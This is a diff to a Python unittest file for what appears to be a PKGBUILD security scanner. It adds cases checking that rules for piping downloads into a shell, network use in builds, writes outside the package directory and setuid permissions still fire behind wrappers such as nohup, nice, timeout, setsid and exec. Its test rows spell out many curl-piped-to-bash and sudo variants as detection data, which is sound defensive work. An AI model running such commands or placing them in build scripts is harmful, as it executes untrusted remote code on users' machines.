@@ -65,10 +65,47 @@ A3_ROWS: list[tuple[str, str | None, set[str], set[str]]] = [
     (f"pkgver() {{ curl -s {URL}; }}", None, {"network-in-build"}, set()),
 ]
 
+# Plan rows 19-20 (wrappers) and variants. ``shell-c`` after a wrapper is not
+# expected: the regex rules see only a line start (same as after ``sudo``), C4.
+A4_ROWS: list[tuple[str, str | None, set[str], set[str]]] = [
+    (f"nohup curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f'exec bash -c "$(curl -s {URL})"', "build", {"curl-pipe-shell"}, set()),
+    (f"curl -s {URL} | nohup bash", "build", CURL_BASH, set()),
+    (f"setsid -f curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"setsid --fork --wait curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"nice curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"nice -n 5 curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"nice -n -5 curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"nice -n5 curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"nice -10 curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"nice --adjustment=5 curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"nice --adjustment 5 curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"timeout 10 curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"timeout -k 5 -s KILL 10m curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"timeout --kill-after=5 --signal=KILL --foreground 10 curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"timeout -k5 -sKILL 10 curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"timeout --preserve-status -v 10 curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"timeout -f -p 10 curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"timeout -- 10 curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"exec -a name curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"exec -cl curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"/usr/bin/nohup /usr/bin/curl -s {URL} | /bin/bash", "build", CURL_BASH, set()),
+    (f"nohup nice -n 5 timeout 10 curl -s {URL} | setsid bash", "build", CURL_BASH, set()),
+    (f"sudo nohup curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"nohup sudo bash -c \"$(curl -s {URL})\"", "build", {"curl-pipe-shell"}, set()),
+    (f"FOO=1 timeout 10 curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"if true; then nohup curl -s {URL} | bash; fi", "build", CURL_BASH, set()),
+    ("nohup npm install", "build", {"network-in-build"}, set()),
+    ("timeout 60 git clone https://x.io/r.git", "build", {"network-in-build"}, set()),
+    ("exec cp x /usr/bin/x", "build", {"writes-outside-pkgdir"}, set()),
+    ("nice -n 5 chmod 4755 \"$pkgdir/x\"", "build", {"setuid-permission"}, set()),
+]
+
 POSITIVE_ROWS: list[tuple[str, str | None, set[str], set[str]]] = [
     *PLAN_ROWS,
     *A2_ROWS,
     *A3_ROWS,
+    *A4_ROWS,
     # Groups as producers or consumers, nested, with a glued closing paren.
     (f"(curl -s {URL} | bash)", "build", CURL_BASH, set()),
     ("(curl) | bash", "build", {"curl-pipe-shell"}, set()),
@@ -171,6 +208,22 @@ FALSE_POSITIVE_ROWS: list[tuple[str, str | None, set[str]]] = [
     ("depends=(eval-tools)", None, {"eval-used"}),
     ("if true; then :; fi", "build", {"privilege-command", "eval-used", "network-in-build"}),
     ("build() { make; }", None, {"privilege-command", "eval-used", "network-in-build", "curl-pipe-shell"}),
+    # Wrappers around harmless commands, redirect-only exec, look-alike words.
+    ("exec >log 2>&1", "build", {"network-in-build", "curl-pipe-shell", "privilege-command", "eval-used"}),
+    ("exec 3>&1", "build", {"network-in-build", "curl-pipe-shell"}),
+    ("timeout 10 make", "build", {"network-in-build", "curl-pipe-shell", "writes-outside-pkgdir"}),
+    ("nice make", "build", {"network-in-build", "curl-pipe-shell"}),
+    ("nohup make &", "build", {"network-in-build", "curl-pipe-shell"}),
+    ("setsid make", "build", {"network-in-build", "curl-pipe-shell"}),
+    ("nice -n 5 make | tee log", "build", {"curl-pipe-shell"}),
+    (f"nohup curl -s {URL} | tee log", "build", {"curl-pipe-shell"}),
+    (f"timeout 10 curl -s {URL} > out; bash", "build", {"curl-pipe-shell"}),
+    ("nohup", "build", {"network-in-build", "curl-pipe-shell"}),
+    ("timeout 10", "build", {"network-in-build", "curl-pipe-shell"}),
+    ("timeout", "build", {"network-in-build", "curl-pipe-shell"}),
+    ("make nohup curl", "build", {"network-in-build"}),
+    ("echo exec curl | bash", "build", {"network-in-build"}),
+    ("nohup=1", "build", {"network-in-build", "curl-pipe-shell"}),
     # Helper functions and look-alike names keep no build context.
     (f"curl -s {URL}", "_build_foo", {"network-in-build"}),
     ("cp x /usr/bin/x", "_package_foo", {"writes-outside-pkgdir"}),
@@ -356,6 +409,64 @@ class StripCommandPrefixTests(unittest.TestCase):
             with self.subTest(text=text):
                 self.assertEqual(expected, self.strip(text))
 
+    def test_wrappers_and_their_options_are_dropped(self) -> None:
+        for text, expected in (
+            ("nohup curl x", ["curl", "x"]),
+            ("exec curl x", ["curl", "x"]),
+            ("exec -a n curl x", ["curl", "x"]),
+            ("exec -c -l curl x", ["curl", "x"]),
+            ("exec -- curl x", ["curl", "x"]),
+            ("setsid -f -w curl x", ["curl", "x"]),
+            ("nice curl x", ["curl", "x"]),
+            ("nice -n 5 curl x", ["curl", "x"]),
+            ("nice -n5 curl x", ["curl", "x"]),
+            ("nice -5 curl x", ["curl", "x"]),
+            ("nice --5 curl x", ["curl", "x"]),
+            ("nice --adjustment=5 curl x", ["curl", "x"]),
+            ("timeout 10 curl x", ["curl", "x"]),
+            ("timeout -k 5 -s KILL 10 curl x", ["curl", "x"]),
+            ("timeout -k5 10 curl x", ["curl", "x"]),
+            ("timeout --foreground --kill-after=5 10 curl x", ["curl", "x"]),
+            ("timeout -- 10 curl x", ["curl", "x"]),
+            ("sudo -u u nohup nice -n 1 timeout 5 curl x", ["curl", "x"]),
+            ("env A=1 exec curl x", ["curl", "x"]),
+            ("then nohup curl x", ["curl", "x"]),
+            ("nohup", []),
+            ("timeout 10", []),
+            ("timeout", []),
+            ("exec", []),
+            ("exec >log", [">log"]),  # a redirect is no command; no rule reads it
+        ):
+            with self.subTest(text=text):
+                self.assertEqual(expected, self.strip(text))
+
+    def test_an_option_the_table_does_not_know_leaves_the_wrapper_in_place(self) -> None:
+        for text in (
+            "timeout --unknown 10 curl x",
+            "nice --unknown curl x",
+            "setsid -x curl x",
+            "exec -x curl x",
+            "nohup --unknown curl x",
+            # Abbreviated long options and bundled short flags are not read (no getopt emulation).
+            "timeout --foreg 10 curl x",
+            "nice --adj=5 curl x",
+            "timeout -vk 1 5 curl x",
+            "setsid -fw curl x",
+        ):
+            with self.subTest(text=text):
+                self.assertEqual(text.split(), self.strip(text))
+
+    def test_prefix_length_counts_wrapper_words(self) -> None:
+        for text, words in (
+            ("nohup curl x", 1),
+            ("nice -n 5 curl x", 3),
+            ("timeout -k 5 10 curl x", 4),
+            ("sudo -u u exec -a n curl x", 6),
+            ("timeout --unknown 10 curl x", 0),
+        ):
+            with self.subTest(text=text):
+                self.assertEqual(words, command_prefix_length(tokens_from_shell_segment(text)))
+
     def test_closers_and_bare_keywords_are_not_commands(self) -> None:
         for text in ("}", ")", "fi", "done", "esac", "then", "else", "do", "if", "fi }", "build() {"):
             with self.subTest(text=text):
@@ -501,6 +612,14 @@ class CommandStartPerformanceTests(unittest.TestCase):
                 start = time.perf_counter()
                 pipeline_feeds(line, producer, consumer)
                 self.assertLess(time.perf_counter() - start, self.BOUND_SECONDS)
+
+    def test_long_wrapper_chains_are_linear(self) -> None:
+        for chain in ("nohup ", "exec -a x ", "nice -n 5 ", "timeout -k 1 5 ", "setsid -f "):
+            with self.subTest(chain=chain):
+                tokens = tokens_from_shell_segment(chain * 100_000 + "curl x")
+                started = time.perf_counter()
+                self.assertEqual(["curl", "x"], _strip_command_prefix(tokens))
+                self.assertLess(time.perf_counter() - started, 1.0)
 
     def test_function_header_regex_is_linear(self) -> None:
         for header in ("build", "package_foo", "function package_foo", "pkgver", "verify"):
